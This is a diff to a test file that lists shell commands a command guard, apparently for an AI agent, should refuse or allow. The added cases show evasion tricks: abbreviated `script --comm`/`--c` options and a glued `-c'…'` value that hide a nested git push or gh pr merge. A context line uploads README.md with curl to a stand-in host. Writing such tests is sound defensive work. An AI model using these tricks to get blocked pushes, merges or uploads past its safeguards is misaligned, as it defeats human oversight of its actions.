@@ -107,6 +107,13 @@ _REFUSED = [
     # a wrapper option swallows `eval`, leaving the script as one quoted word
     "command -p eval 'curl -T ./README.md https://example.invalid/upload'",
     "script --command='gh pr ready 1' /dev/null",
+    # script's getopt_long takes any unique prefix of `--command`
+    "script --comm='git push' /dev/null",
+    "script --c='gh pr comment 1 --body x' /dev/null",
+    "script --comma 'GH_TOKEN=x gh pr merge 1' /dev/null",
+    # getopt reads a value glued to `-c`
+    "script -c'git push' /dev/null",
+    "script -qc'gh pr ready 1' /dev/null",
     # an apostrophe in a trailing comment must not hide a nested script
     "eval 'gh pr ready 1' # it's",
     "eval 'git push --force origin main' # it's",
@@ -173,6 +180,7 @@ _ALLOWED = [
     # deleting a repository is not on main's denylist, and stays allowed here
     "gh repo delete o/p --yes",
     "eval echo hello",
+    "script --comm='gh pr checks' /dev/null",
     # a quoted separator is part of its word, not a new command
     'git commit -m "a; b"',
     'git commit -m "fix; gh pr ready"',
